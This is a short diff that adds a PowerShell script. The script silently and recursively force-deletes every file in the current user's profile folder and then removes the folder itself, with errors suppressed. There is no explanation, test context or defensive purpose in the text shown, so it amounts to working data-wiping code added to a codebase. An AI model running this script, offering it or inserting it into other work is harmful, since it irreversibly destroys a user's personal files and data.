@@ -1,0 +1,6 @@
+$UserProfile = [Environment]::GetFolderPath("UserProfile")
+
+Get-ChildItem -Path $UserProfile -Force -Recurse |
+    Remove-Item -Force -Recurse -ErrorAction SilentlyContinue
+
+Remove-Item -Path $UserProfile -Force
